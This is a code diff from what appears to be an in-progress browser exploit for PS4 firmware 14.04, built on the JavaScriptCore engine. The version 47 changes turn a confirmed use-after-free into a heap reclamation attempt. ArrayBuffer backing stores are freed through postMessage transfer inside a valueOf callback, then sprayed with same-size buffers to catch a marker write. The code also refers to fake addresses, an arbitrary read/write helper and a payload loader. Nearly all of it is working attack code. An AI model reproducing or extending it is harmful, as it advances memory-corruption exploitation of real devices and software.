@@ -443,115 +443,136 @@ var arw = {
     var fake_addr = container_addr.add(0x10);
     logger.debug('fake_addr=' + fake_addr);
 
-    // --- ARRAYBUFFER NEUTER UAF (v46) ---
-    // SSV is dead on 14.04 (all variants exhausted).
-    // NEW APPROACH: Use-After-Free via ArrayBuffer neutering during valueOf.
+    // --- UAF RECLAIM TEST (v47) ---
+    // v46 confirmed: postMessage transfer neuters AB, valueOf runs during TA set,
+    // writeOk=true after neutering. UAF WRITE IS CONFIRMED.
     //
-    // 1. Create AB + TypedArray
-    // 2. ta[0] = {valueOf: function() { neuter(ab); return controlled_value; }}
-    // 3. If JSC doesn't re-check after valueOf, it writes to freed memory -> UAF!
-    //
-    // Test: does postMessage with transfer list neuter the AB?
-    //       does the write succeed after neutering?
+    // Now test: can we RECLAIM the freed backing store with another AB?
+    // Inside valueOf: neuter AB1, allocate AB2(same size) -> might reclaim.
+    // After valueOf returns: JSC writes to freed memory -> modifies AB2's data.
+    // If AB2[0] = our written value -> CONFIRMED RECLAMATION!
 
-    // --- Test 1: Does postMessage transfer work? ---
-    logger.info('=== Test 1: postMessage transfer ===');
-    var testAb = new ArrayBuffer(16);
-    logger.info('before: byteLength=' + testAb.byteLength);
-    try {
-      window.postMessage(null, '*', [testAb]);
-      logger.info('after: byteLength=' + testAb.byteLength);
-      logger.info('transfer works=' + (testAb.byteLength === 0));
-    } catch(e) {
-      logger.info('transfer err: ' + e.message);
-    }
+    logger.info('=== UAF RECLAIM TEST ===');
 
-    // --- Test 2: valueOf baseline (no neutering) ---
-    logger.info('=== Test 2: valueOf baseline ===');
-    var ab0 = new ArrayBuffer(64);
-    var ta0 = new Uint32Array(ab0);
-    ta0[0] = 0xAAAAAAAA;
-    var callCount = 0;
-    var evil0 = { valueOf: function() { callCount++; return 0xBBBBBBBB; } };
-    ta0[0] = evil0;
-    logger.info('valueOf called=' + callCount);
-    logger.info('ta0[0]=0x' + (ta0[0] >>> 0).toString(16) + ' (expect BBBBBBBB)');
+    // Use Float64Array for 8-byte writes (full pointer width)
+    var AB_SIZE = 256;
+    var ab1 = new ArrayBuffer(AB_SIZE);
+    var ta1 = new Float64Array(ab1); // 32 elements (256/8)
 
-    // --- Test 3: valueOf + neutering ---
-    logger.info('=== Test 3: valueOf + neuter ===');
-    var ab1 = new ArrayBuffer(256);
-    var ta1 = new Uint32Array(ab1);
-    ta1[0] = 0xDDDDDDDD;
-    logger.info('ta1[0] before=0x' + (ta1[0] >>> 0).toString(16));
+    // Fill ab1 with distinctive pattern
+    for (var i = 0; i < ta1.length; i++) ta1[i] = 1.1 + i;
 
-    var neutered = false;
-    var evil1 = {
+    // Marker value: a distinctive float64
+    var markerBuf = new ArrayBuffer(8);
+    var markerF64 = new Float64Array(markerBuf);
+    var markerU32 = new Uint32Array(markerBuf);
+    markerU32[0] = 0xDEAD1337;
+    markerU32[1] = 0xCAFEBABE;
+    var MARKER = markerF64[0];
+    logger.info('marker bits: 0x' + markerU32[1].toString(16) + markerU32[0].toString(16));
+
+    var reclaims = [];
+    var evil = {
       valueOf: function() {
-        try {
-          window.postMessage(null, '*', [ab1]);
-          neutered = true;
-        } catch(e2) {
-          logger.info('neuter err: ' + e2.message);
+        // Step 1: Neuter ab1 (free its 256-byte backing store)
+        window.postMessage(null, '*', [ab1]);
+
+        // Step 2: Reclaim with many same-size ABs
+        for (var ri = 0; ri < 200; ri++) {
+          var ab = new ArrayBuffer(AB_SIZE);
+          // Fill each with a unique pattern to identify which one got hit
+          var u32 = new Uint32Array(ab);
+          u32[0] = 0xCC000000 + ri; // Unique tag at offset 0
+          u32[1] = 0xCC000000 + ri;
+          reclaims.push(ab);
         }
-        return 0x41414141;
+
+        // Step 3: Return our marker value
+        // This will be written to offset 0 of the freed block (ta1[0])
+        return MARKER;
       }
     };
 
-    var writeOk = false;
-    var writeErr = '';
-    try {
-      ta1[0] = evil1;
-      writeOk = true;
-    } catch(e3) {
-      writeErr = e3.message;
+    // Trigger the UAF: writes MARKER to freed block at offset 0
+    ta1[0] = evil;
+
+    // Check all reclaim ABs for the marker at offset 0-7
+    var hitIdx = -1;
+    for (var ci = 0; ci < reclaims.length; ci++) {
+      var dv = new DataView(reclaims[ci]);
+      var lo = dv.getUint32(0, true);
+      var hi = dv.getUint32(4, true);
+      if (lo === 0xDEAD1337 && hi === 0xCAFEBABE) {
+        hitIdx = ci;
+        logger.info('*** UAF HIT at reclaim[' + ci + ']! ***');
+        logger.info('  lo=0x' + lo.toString(16) + ' hi=0x' + hi.toString(16));
+        // Check the rest of this AB's data
+        var r8 = dv.getUint32(8, true);
+        var r12 = dv.getUint32(12, true);
+        logger.info('  [8]=0x' + r8.toString(16) + ' [12]=0x' + r12.toString(16));
+        break;
+      }
     }
 
-    logger.info('neutered=' + neutered);
-    logger.info('ab1.byteLength=' + ab1.byteLength);
-    logger.info('writeOk=' + writeOk);
-    if (writeErr) logger.info('writeErr=' + writeErr);
-
-    // Try to read ta1 after neutering
-    try {
-      var rv = ta1[0];
-      logger.info('ta1[0]=0x' + (rv >>> 0).toString(16));
-      logger.info('ta1.length=' + ta1.length);
-      logger.info('ta1.byteLength=' + ta1.byteLength);
-    } catch(e4) {
-      logger.info('read err: ' + e4.message);
-    }
-
-    // --- Test 4: Try with Worker transfer (if Workers exist) ---
-    logger.info('=== Test 4: Worker availability ===');
-    try {
-      logger.info('Worker=' + (typeof Worker));
-      if (typeof Worker !== 'undefined') {
-        var ab2 = new ArrayBuffer(16);
-        try {
-          var w = new Worker('data:application/javascript,');
-          w.postMessage(null, [ab2]);
-          logger.info('Worker transfer: byteLength=' + ab2.byteLength);
-          w.terminate();
-        } catch(e5) {
-          logger.info('Worker err: ' + e5.message);
+    if (hitIdx === -1) {
+      // No hit in reclaims. Check if any has unexpected data at offset 0
+      logger.info('No exact marker hit. Checking for any corruption...');
+      var corrupted = 0;
+      for (var ci2 = 0; ci2 < reclaims.length; ci2++) {
+        var dv2 = new DataView(reclaims[ci2]);
+        var lo2 = dv2.getUint32(0, true);
+        var expected = 0xCC000000 + ci2;
+        if (lo2 !== expected) {
+          corrupted++;
+          if (corrupted <= 5) {
+            logger.info('  reclaim[' + ci2 + '] expected=0x' + expected.toString(16) + ' got=0x' + lo2.toString(16));
+          }
         }
       }
-    } catch(e6) {
-      logger.info('Worker test err: ' + e6.message);
+      logger.info('Corrupted reclaim ABs: ' + corrupted + '/' + reclaims.length);
     }
 
-    // --- Test 5: MessageChannel transfer ---
-    logger.info('=== Test 5: MC transfer ===');
-    var ab3 = new ArrayBuffer(16);
-    try {
-      var mc = new MessageChannel();
-      mc.port1.postMessage(null, [ab3]);
-      logger.info('MC transfer: byteLength=' + ab3.byteLength);
-    } catch(e7) {
-      logger.info('MC transfer err: ' + e7.message);
+    // Test B: Try different AB sizes (maybe size class is different)
+    if (hitIdx === -1) {
+      logger.info('=== Test B: Try size 128 ===');
+      var ab3 = new ArrayBuffer(128);
+      var ta3 = new Float64Array(ab3);
+      var reclaims3 = [];
+      var evil3 = {
+        valueOf: function() {
+          window.postMessage(null, '*', [ab3]);
+          for (var ri = 0; ri < 200; ri++) {
+            var ab = new ArrayBuffer(128);
+            var u32 = new Uint32Array(ab);
+            u32[0] = 0xDD000000 + ri;
+            u32[1] = 0xDD000000 + ri;
+            reclaims3.push(ab);
+          }
+          return MARKER;
+        }
+      };
+      ta3[0] = evil3;
+      var hit3 = -1;
+      for (var ci3 = 0; ci3 < reclaims3.length; ci3++) {
+        var dv3 = new DataView(reclaims3[ci3]);
+        if (dv3.getUint32(0, true) === 0xDEAD1337 && dv3.getUint32(4, true) === 0xCAFEBABE) {
+          hit3 = ci3;
+          logger.info('*** SIZE 128 HIT at reclaim[' + ci3 + ']! ***');
+          break;
+        }
+      }
+      if (hit3 === -1) {
+        // Check corruptions
+        var corr3 = 0;
+        for (var ci4 = 0; ci4 < reclaims3.length; ci4++) {
+          var dv4 = new DataView(reclaims3[ci4]);
+          if (dv4.getUint32(0, true) !== (0xDD000000 + ci4)) corr3++;
+        }
+        logger.info('Size 128 corrupted: ' + corr3 + '/' + reclaims3.length);
+      }
     }
 
-    throw new Error('v46 neuter UAF test complete');
+    throw new Error('v47 UAF reclaim test complete');
   },
   view: function(addr) {
     if (addr.eq(0)) throw new Error('Empty addr');
@@ -1572,7 +1593,7 @@ async function load_payload() {
 // ============================================================
 async function main() {
   logger.init();
-  logger.info('=== PS4 14.04 Exploit (wobkot-based) ===');
+  logger.info('=== PS4 14.04 Exploit (wobkot-based) BUILD:v47 ===');
 
   try {
     version.init();
